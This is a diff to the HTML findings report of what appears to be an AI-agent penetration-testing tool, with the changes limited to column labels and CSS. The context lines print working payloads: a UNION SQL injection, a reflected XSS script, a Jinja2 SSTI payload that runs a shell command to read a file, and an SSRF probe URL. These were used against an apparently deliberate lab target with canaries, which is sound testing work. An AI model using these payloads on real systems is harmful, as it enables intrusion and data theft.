@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
 <meta charset="utf-8">
-<meta http-equiv="Content-Security-Policy" content="default-src &#39;none&#39;; style-src &#39;sha256-Iv8B6Gbabiia4ASDnovUG7mMfUI2XAy7lnZG7mFN4q8=&#39;; img-src data:; font-src data:; base-uri &#39;none&#39;; form-action &#39;none&#39;">
+<meta http-equiv="Content-Security-Policy" content="default-src &#39;none&#39;; style-src &#39;sha256-fFUoKGCfC0ELt9pyUNwk9dUBbBRdptCqPIxx3zQohrk=&#39;; img-src data:; font-src data:; base-uri &#39;none&#39;; form-action &#39;none&#39;">
 <meta name="referrer" content="no-referrer">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <meta name="color-scheme" content="dark light">
@@ -201,7 +201,7 @@ table.grid td.name.known { white-space: nowrap; overflow-wrap: normal; min-width
    without script */
 .ft { border-top: 1px solid var(--zt-line); font-size: 14px; }
 .ft .row { display: grid; align-items: center;
-  grid-template-columns: 17ch 5rem 7rem minmax(0, 5fr) 6rem minmax(0, 4fr); }
+  grid-template-columns: 17ch 5rem 7rem minmax(0, 5fr) calc(10ch + 24px) minmax(0, 4fr); }
 .ft .row > span { padding: 0 12px; min-width: 0; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
 .ft .head { height: 36px; background: var(--zt-surface-1); color: var(--zt-text-faint); border-bottom: 1px solid var(--zt-line-strong);
   border-left: 2px solid transparent; }
@@ -220,7 +220,7 @@ table.grid td.name.known { white-space: nowrap; overflow-wrap: normal; min-width
 .ft .c-why { color: var(--zt-text-muted); }
 .ft .head > span { font-family: var(--zt-font-mono); font-size: 12px; line-height: 1; letter-spacing: 0.04em; font-weight: 500; text-transform: uppercase; }
 @media (max-width: 1000px) {
-  .ft .row { grid-template-columns: 17ch 4rem 6rem minmax(0, 1fr) 5.5rem; }
+  .ft .row { grid-template-columns: 17ch 4rem 6rem minmax(0, 1fr) calc(10ch + 24px); }
   .ft .c-why { display: none; }
 }
 /* phones: the route gets a line of its own under verdict, number and
@@ -297,9 +297,9 @@ footer.f p + p { margin-top: 8px; }
   <header><h2>Findings</h2><p>Every candidate the agents submitted, confirmed rows first. A verdict comes from a deterministic oracle replaying the PoC against a reset target, never from the agent. Open a row for its evidence.</p></header>
   <p class="legend small muted">Every confirmed finding was re-run against a freshly reset copy of the target and reproduced (replay oracle).</p>
   <div class="ft">
-    <div class="row head" aria-hidden="true"><span class="c-v">Verdict</span><span class="c-n">#</span><span class="c-cls">Class</span><span class="c-route">Route</span><span class="c-o">Oracle</span><span class="c-why">Why</span></div>
+    <div class="row head" aria-hidden="true"><span class="c-v">Verdict</span><span class="c-n">#</span><span class="c-cls">Class</span><span class="c-route">Route</span><span class="c-o">Proven by</span><span class="c-why">Why</span></div>
     <details class="confirmed">
-      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>001</span><span class="c-cls"><span class="vh">Class: </span>injection</span><span class="c-route"><span class="vh">Route: </span>GET /items</span><span class="c-o"><span class="vh">Oracle: </span>canary</span><span class="c-why"><span class="vh">Why: </span>canary planted as secrets table row surfaced in the response to PoC request 0</span></summary>
+      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>001</span><span class="c-cls"><span class="vh">Class: </span>injection</span><span class="c-route"><span class="vh">Route: </span>GET /items</span><span class="c-o"><span class="vh">Proven by: </span>canary</span><span class="c-why"><span class="vh">Why: </span>canary planted as secrets table row surfaced in the response to PoC request 0</span></summary>
       <div class="fbody"><h3 class="title">UNION-based SQL injection in GET /items id parameter</h3>
         <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261212-153000-a1b2-001</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-89</dd></div><div><dt class="lab">Source location</dt><dd>app/app.py:108</dd></div><div><dt class="lab">Specialist</dt><dd>exploit-injection</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261212-153000-a1b2-001.json</dd></div><div><dt class="lab">Submitted request</dt><dd>GET /items?id=0%20UNION%20SELECT%20value%20FROM%20secrets--</dd></div></dl>
         <h4 class="lab sub-h">Oracle evidence</h4>
@@ -326,7 +326,7 @@ zt-canary-4f1c9e0b7a2d</pre></figure></div>
       </div>
     </details>
     <details class="confirmed">
-      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>003</span><span class="c-cls"><span class="vh">Class: </span>xss</span><span class="c-route"><span class="vh">Route: </span>GET /reflect</span><span class="c-o"><span class="vh">Oracle: </span>browser</span><span class="c-why"><span class="vh">Why: </span>victim Chrome ran the injected probe with this visit&#39;s zt_canary cookie; the request below is the GET the browser sent (the agent&#39;s method, body and headers are never sent)</span></summary>
+      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>003</span><span class="c-cls"><span class="vh">Class: </span>xss</span><span class="c-route"><span class="vh">Route: </span>GET /reflect</span><span class="c-o"><span class="vh">Proven by: </span>browser</span><span class="c-why"><span class="vh">Why: </span>victim Chrome ran the injected probe with this visit&#39;s zt_canary cookie; the request below is the GET the browser sent (the agent&#39;s method, body and headers are never sent)</span></summary>
       <div class="fbody"><h3 class="title">Reflected XSS in GET /reflect q parameter</h3>
         <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261212-153000-a1b2-003</dd></div><div><dt class="lab">Severity</dt><dd>medium</dd></div><div><dt class="lab">CWE</dt><dd>CWE-79</dd></div><div><dt class="lab">Source location</dt><dd>app/app.py:141</dd></div><div><dt class="lab">Specialist</dt><dd>exploit-xss</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261212-153000-a1b2-003.json</dd></div><div><dt class="lab">Submitted request</dt><dd>GET /reflect?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E</dd></div></dl>
         <h4 class="lab sub-h">Oracle evidence</h4>
@@ -357,7 +357,7 @@ User-Agent: zerotrust-attacker/0.x</pre></figure></div>
       </div>
     </details>
     <details class="confirmed">
-      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>006</span><span class="c-cls"><span class="vh">Class: </span>authz</span><span class="c-route"><span class="vh">Route: </span>GET /api/notes/1</span><span class="c-o"><span class="vh">Oracle: </span>canary</span><span class="c-why"><span class="vh">Why: </span>canary planted as admin note body surfaced in the response to PoC request 1</span></summary>
+      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>006</span><span class="c-cls"><span class="vh">Class: </span>authz</span><span class="c-route"><span class="vh">Route: </span>GET /api/notes/1</span><span class="c-o"><span class="vh">Proven by: </span>canary</span><span class="c-why"><span class="vh">Why: </span>canary planted as admin note body surfaced in the response to PoC request 1</span></summary>
       <div class="fbody"><h3 class="title">IDOR: GET /api/notes/&lt;id&gt; returns any user&#39;s note without an ownership check</h3>
         <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261212-153000-a1b2-006</dd></div><div><dt class="lab">Severity</dt><dd>high</dd></div><div><dt class="lab">CWE</dt><dd>CWE-639</dd></div><div><dt class="lab">Source location</dt><dd>app/app.py:226</dd></div><div><dt class="lab">Specialist</dt><dd>exploit-authz</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261212-153000-a1b2-006.json</dd></div><div><dt class="lab">Submitted request</dt><dd>GET /api/notes/1</dd></div><div><dt class="lab">Route template</dt><dd>GET /api/notes/{id}</dd></div></dl>
         <h4 class="lab sub-h">Oracle evidence</h4>
@@ -385,7 +385,7 @@ username=attacker&amp;password=attacker-pw</pre></figure><p class="small muted d
       </div>
     </details>
     <details class="confirmed">
-      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>007</span><span class="c-cls"><span class="vh">Class: </span>ssti</span><span class="c-route"><span class="vh">Route: </span>GET /render</span><span class="c-o"><span class="vh">Oracle: </span>canary</span><span class="c-why"><span class="vh">Why: </span>canary planted as /tmp/zt_ssti_flag.txt surfaced in the response to PoC request 0</span></summary>
+      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-confirmed">CONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>007</span><span class="c-cls"><span class="vh">Class: </span>ssti</span><span class="c-route"><span class="vh">Route: </span>GET /render</span><span class="c-o"><span class="vh">Proven by: </span>canary</span><span class="c-why"><span class="vh">Why: </span>canary planted as /tmp/zt_ssti_flag.txt surfaced in the response to PoC request 0</span></summary>
       <div class="fbody"><h3 class="title">Jinja2 SSTI in GET /render name parameter reads files</h3>
         <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261212-153000-a1b2-007</dd></div><div><dt class="lab">Severity</dt><dd>critical</dd></div><div><dt class="lab">CWE</dt><dd>CWE-1336</dd></div><div><dt class="lab">Source location</dt><dd>app/app.py:258</dd></div><div><dt class="lab">Specialist</dt><dd>exploit-ssti</dd></div><div><dt class="lab">PoC file</dt><dd>pocs/20261212-153000-a1b2-007.json</dd></div><div><dt class="lab">Submitted request</dt><dd>GET /render?name=%7B%7Bcycler.__init__.__globals__.os.popen(%27cat%20%2Ftmp%2Fzt_ssti_flag.txt%27).read()%7D%7D</dd></div></dl>
         <h4 class="lab sub-h">Oracle evidence</h4>
@@ -408,7 +408,7 @@ Content-Type: text/html; charset=utf-8
       </div>
     </details>
     <details class="error">
-      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-error">ERROR</span></span><span class="c-n"><span class="vh">Candidate: </span>004</span><span class="c-cls"><span class="vh">Class: </span>xss</span><span class="c-route"><span class="vh">Route: </span>POST /submit</span><span class="c-o"><span class="vh">Oracle: </span>browser</span><span class="c-why"><span class="vh">Why: </span>browser oracle error: victim session check GET /inbox answered 500 after reset; stored XSS could not be checked</span></summary>
+      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-error">ERROR</span></span><span class="c-n"><span class="vh">Candidate: </span>004</span><span class="c-cls"><span class="vh">Class: </span>xss</span><span class="c-route"><span class="vh">Route: </span>POST /submit</span><span class="c-o empty"><span class="vh">Proven by: </span>—</span><span class="c-why"><span class="vh">Why: </span>browser oracle error: victim session check GET /inbox answered 500 after reset; stored XSS could not be checked</span></summary>
       <div class="fbody"><h3 class="title">Stored XSS: /submit message rendered unescaped on /inbox</h3><p class="callout">Error: confirmation could not be completed. This is not evidence that the candidate is a false positive.</p>
         <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261212-153000-a1b2-004</dd></div><div><dt class="lab">Verdict</dt><dd class="v-error">ERROR</dd></div><div><dt class="lab">Submitted request</dt><dd>POST /submit</dd></div></dl>
         <h4 class="lab sub-h">Oracle notes</h4>
@@ -416,7 +416,7 @@ Content-Type: text/html; charset=utf-8
       </div>
     </details>
     <details class="unconfirmed">
-      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-unconfirmed">UNCONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>002</span><span class="c-cls"><span class="vh">Class: </span>injection</span><span class="c-route"><span class="vh">Route: </span>GET /search</span><span class="c-o"><span class="vh">Oracle: </span>canary</span><span class="c-why"><span class="vh">Why: </span>canary oracle: replayed PoC: no canary in the response (HTTP 200, 7 bytes)</span></summary>
+      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-unconfirmed">UNCONFIRMED</span></span><span class="c-n"><span class="vh">Candidate: </span>002</span><span class="c-cls"><span class="vh">Class: </span>injection</span><span class="c-route"><span class="vh">Route: </span>GET /search</span><span class="c-o empty"><span class="vh">Proven by: </span>—</span><span class="c-why"><span class="vh">Why: </span>canary oracle: replayed PoC: no canary in the response (HTTP 200, 7 bytes)</span></summary>
       <div class="fbody"><h3 class="title">Possible SQL injection in GET /search id parameter</h3><p class="callout">Unconfirmed: at least one applicable oracle ran and none observed the exploit. Any applicable oracle that did not run is named in the notes.</p>
         <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261212-153000-a1b2-002</dd></div><div><dt class="lab">Verdict</dt><dd class="v-unconfirmed">UNCONFIRMED</dd></div><div><dt class="lab">Submitted request</dt><dd>GET /search?id=0%20UNION%20SELECT%20value%20FROM%20secrets--</dd></div></dl>
         <h4 class="lab sub-h">Oracle notes</h4>
@@ -424,7 +424,7 @@ Content-Type: text/html; charset=utf-8
       </div>
     </details>
     <details class="not_evaluated">
-      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-not_evaluated">NOT EVALUATED</span></span><span class="c-n"><span class="vh">Candidate: </span>005</span><span class="c-cls"><span class="vh">Class: </span>ssrf</span><span class="c-route"><span class="vh">Route: </span>GET /fetch</span><span class="c-o"><span class="vh">Oracle: </span>oob</span><span class="c-why"><span class="vh">Why: </span>oob oracle disabled: sandbox: OOB sink down: zt-oob exited (code 137) when the attacker was stopped</span></summary>
+      <summary class="row"><span class="c-v"><span class="vh">Verdict: </span><span class="v v-not_evaluated">NOT EVALUATED</span></span><span class="c-n"><span class="vh">Candidate: </span>005</span><span class="c-cls"><span class="vh">Class: </span>ssrf</span><span class="c-route"><span class="vh">Route: </span>GET /fetch</span><span class="c-o empty"><span class="vh">Proven by: </span>—</span><span class="c-why"><span class="vh">Why: </span>oob oracle disabled: sandbox: OOB sink down: zt-oob exited (code 137) when the attacker was stopped</span></summary>
       <div class="fbody"><h3 class="title">Server-side request forgery in GET /fetch url parameter</h3><p class="callout">Not evaluated: no applicable oracle could run. Not evaluated is not a refutation.</p>
         <dl class="sum compact"><div><dt class="lab">Candidate</dt><dd>20261212-153000-a1b2-005</dd></div><div><dt class="lab">Verdict</dt><dd class="v-not_evaluated">NOT EVALUATED</dd></div><div><dt class="lab">Submitted request</dt><dd>GET /fetch?url=http%3A%2F%2Fzt-oob%3A8080%2Ft-8c41d2</dd></div></dl>
         <h4 class="lab sub-h">Oracle notes</h4>
